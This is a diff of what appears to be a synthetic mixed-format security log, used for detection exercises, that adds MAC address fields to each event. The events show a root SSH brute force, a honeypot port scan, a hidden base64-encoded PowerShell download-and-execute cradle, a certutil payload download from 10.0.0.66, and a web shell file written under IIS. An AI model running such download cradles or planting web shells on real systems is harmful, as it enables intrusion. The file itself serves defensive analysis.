@@ -1,48 +1,48 @@
-type=USER_LOGIN msg=audit(2026-11-30T10:01:00+00:00): pid=2314 uid=0 auid=0 acct="alice" exe="/usr/sbin/sshd" addr=10.0.0.10 res=success hostname=linux-lab key="sshd"
-type=USER_LOGIN msg=audit(2026-11-30T10:04:00+00:00): pid=2314 uid=0 auid=0 acct="alice" exe="/usr/sbin/sshd" addr=10.0.0.10 res=success hostname=linux-lab key="sshd"
-type=USER_LOGIN msg=audit(2026-11-30T10:09:00+00:00): pid=2314 uid=0 auid=0 acct="alice" exe="/usr/sbin/sshd" addr=10.0.0.10 res=success hostname=linux-lab key="sshd"
-type=USER_LOGIN msg=audit(2026-11-30T10:14:00+00:00): pid=2314 uid=0 auid=0 acct="alice" exe="/usr/sbin/sshd" addr=10.0.0.10 res=success hostname=linux-lab key="sshd"
-type=USER_LOGIN msg=audit(2026-11-30T10:19:00+00:00): pid=2314 uid=0 auid=0 acct="alice" exe="/usr/sbin/sshd" addr=10.0.0.10 res=success hostname=linux-lab key="sshd"
-{"EventID": 1, "UtcTime": "2026-11-30T10:05:00+00:00", "Computer": "WIN-DESK", "Image": "C:\\Windows\\System32\\notepad.exe", "ParentImage": "C:\\Windows\\explorer.exe", "User": "WIN-DESK\\analyst", "CommandLine": "notepad.exe"}
-{"EventID": 11, "UtcTime": "2026-11-30T10:07:00+00:00", "Computer": "WIN-DESK", "Image": "C:\\Windows\\System32\\notepad.exe", "TargetFilename": "C:\\Users\\analyst\\notes.txt"}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:00+00:00", "sensor": "honeypot-01", "src_ip": "203.0.113.9", "dst_port": 2222}
-type=USER_AUTH msg=audit(2026-11-30T10:05:00+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed hostname=linux-lab key="sshd"
-type=USER_AUTH msg=audit(2026-11-30T10:05:06+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed hostname=linux-lab key="sshd"
-type=USER_AUTH msg=audit(2026-11-30T10:05:12+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed hostname=linux-lab key="sshd"
-type=USER_AUTH msg=audit(2026-11-30T10:05:18+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed hostname=linux-lab key="sshd"
-type=USER_AUTH msg=audit(2026-11-30T10:05:24+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed hostname=linux-lab key="sshd"
-type=USER_AUTH msg=audit(2026-11-30T10:05:30+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed hostname=linux-lab key="sshd"
-type=USER_AUTH msg=audit(2026-11-30T10:05:36+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed hostname=linux-lab key="sshd"
-type=USER_AUTH msg=audit(2026-11-30T10:05:42+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed hostname=linux-lab key="sshd"
-type=USER_AUTH msg=audit(2026-11-30T10:05:48+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed hostname=linux-lab key="sshd"
-type=USER_AUTH msg=audit(2026-11-30T10:05:54+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed hostname=linux-lab key="sshd"
-type=USER_LOGIN msg=audit(2026-11-30T10:06:09+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=success hostname=linux-lab key="sshd"
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:30+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 2222}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:31+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 21}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:32+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 22}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:33+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 23}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:34+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 24}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:35+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 25}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:36+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 26}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:37+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 27}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:38+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 28}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:39+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 29}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:40+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 30}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:41+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 31}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:42+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 32}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:43+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 33}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:44+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 34}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:45+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 35}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:46+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 36}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:47+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 37}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:48+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 38}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:49+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 39}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:50+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 40}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:51+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 41}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:52+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 42}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:53+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 43}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:54+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 44}
-{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:55+00:00", "sensor": "honeypot-01", "src_ip": "10.0.0.77", "dst_port": 45}
-{"EventID": 1, "UtcTime": "2026-11-30T10:07:00+00:00", "Computer": "WIN-DESK", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "WIN-DESK\\svc_web", "CommandLine": "powershell.exe -nop -w hidden -enc SUVYIChOZXctT2JqZWN0IE5ldC5XZWJDbGllbnQpLkRvd25sb2FkU3RyaW5nKCdodHRwOi8vMTAuMC4wLjY2L2EucHMxJyk="}
-{"EventID": 1, "UtcTime": "2026-11-30T10:07:10+00:00", "Computer": "WIN-DESK", "Image": "C:\\Windows\\System32\\certutil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "WIN-DESK\\svc_web", "CommandLine": "certutil.exe -urlcache -split -f http://10.0.0.66/p.exe C:\\Temp\\p.exe"}
-{"EventID": 11, "UtcTime": "2026-11-30T10:07:25+00:00", "Computer": "WIN-DESK", "Image": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "User": "IIS APPPOOL\\DefaultAppPool", "ParentImage": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "TargetFilename": "C:\\inetpub\\wwwroot\\shell.aspx"}
+type=USER_LOGIN msg=audit(2026-11-30T10:01:00+00:00): pid=2314 uid=0 auid=0 acct="alice" exe="/usr/sbin/sshd" addr=10.0.0.10 res=success mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+type=USER_LOGIN msg=audit(2026-11-30T10:04:00+00:00): pid=2314 uid=0 auid=0 acct="alice" exe="/usr/sbin/sshd" addr=10.0.0.10 res=success mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+type=USER_LOGIN msg=audit(2026-11-30T10:09:00+00:00): pid=2314 uid=0 auid=0 acct="alice" exe="/usr/sbin/sshd" addr=10.0.0.10 res=success mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+type=USER_LOGIN msg=audit(2026-11-30T10:14:00+00:00): pid=2314 uid=0 auid=0 acct="alice" exe="/usr/sbin/sshd" addr=10.0.0.10 res=success mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+type=USER_LOGIN msg=audit(2026-11-30T10:19:00+00:00): pid=2314 uid=0 auid=0 acct="alice" exe="/usr/sbin/sshd" addr=10.0.0.10 res=success mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+{"EventID": 1, "UtcTime": "2026-11-30T10:05:00+00:00", "Computer": "WIN-DESK", "MacAddress": "00:50:56:9A:1D:42", "Image": "C:\\Windows\\System32\\notepad.exe", "ParentImage": "C:\\Windows\\explorer.exe", "User": "WIN-DESK\\analyst", "CommandLine": "notepad.exe"}
+{"EventID": 11, "UtcTime": "2026-11-30T10:07:00+00:00", "Computer": "WIN-DESK", "MacAddress": "00:50:56:9A:1D:42", "Image": "C:\\Windows\\System32\\notepad.exe", "TargetFilename": "C:\\Users\\analyst\\notes.txt"}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:00+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "203.0.113.9", "dst_port": 2222}
+type=USER_AUTH msg=audit(2026-11-30T10:05:00+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+type=USER_AUTH msg=audit(2026-11-30T10:05:06+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+type=USER_AUTH msg=audit(2026-11-30T10:05:12+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+type=USER_AUTH msg=audit(2026-11-30T10:05:18+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+type=USER_AUTH msg=audit(2026-11-30T10:05:24+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+type=USER_AUTH msg=audit(2026-11-30T10:05:30+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+type=USER_AUTH msg=audit(2026-11-30T10:05:36+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+type=USER_AUTH msg=audit(2026-11-30T10:05:42+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+type=USER_AUTH msg=audit(2026-11-30T10:05:48+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+type=USER_AUTH msg=audit(2026-11-30T10:05:54+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=failed mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+type=USER_LOGIN msg=audit(2026-11-30T10:06:09+00:00): pid=2314 uid=0 auid=0 acct="root" exe="/usr/sbin/sshd" addr=10.0.0.66 res=success mac=00:50:56:3C:7B:11 hostname=linux-lab key="sshd"
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:30+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 2222}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:31+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 21}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:32+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 22}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:33+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 23}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:34+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 24}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:35+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 25}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:36+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 26}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:37+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 27}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:38+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 28}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:39+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 29}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:40+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 30}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:41+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 31}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:42+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 32}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:43+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 33}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:44+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 34}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:45+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 35}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:46+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 36}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:47+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 37}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:48+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 38}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:49+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 39}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:50+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 40}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:51+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 41}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:52+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 42}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:53+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 43}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:54+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 44}
+{"eventid": "cowrie.session.connect", "timestamp": "2026-11-30T10:06:55+00:00", "sensor": "honeypot-01", "mac": "08:00:27:AA:31:07", "src_ip": "10.0.0.77", "dst_port": 45}
+{"EventID": 1, "UtcTime": "2026-11-30T10:07:00+00:00", "Computer": "WIN-DESK", "MacAddress": "00:50:56:9A:1D:42", "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "WIN-DESK\\svc_web", "CommandLine": "powershell.exe -nop -w hidden -enc SUVYIChOZXctT2JqZWN0IE5ldC5XZWJDbGllbnQpLkRvd25sb2FkU3RyaW5nKCdodHRwOi8vMTAuMC4wLjY2L2EucHMxJyk="}
+{"EventID": 1, "UtcTime": "2026-11-30T10:07:10+00:00", "Computer": "WIN-DESK", "MacAddress": "00:50:56:9A:1D:42", "Image": "C:\\Windows\\System32\\certutil.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "WIN-DESK\\svc_web", "CommandLine": "certutil.exe -urlcache -split -f http://10.0.0.66/p.exe C:\\Temp\\p.exe"}
+{"EventID": 11, "UtcTime": "2026-11-30T10:07:25+00:00", "Computer": "WIN-DESK", "MacAddress": "00:50:56:9A:1D:42", "Image": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "User": "IIS APPPOOL\\DefaultAppPool", "ParentImage": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "TargetFilename": "C:\\inetpub\\wwwroot\\shell.aspx"}
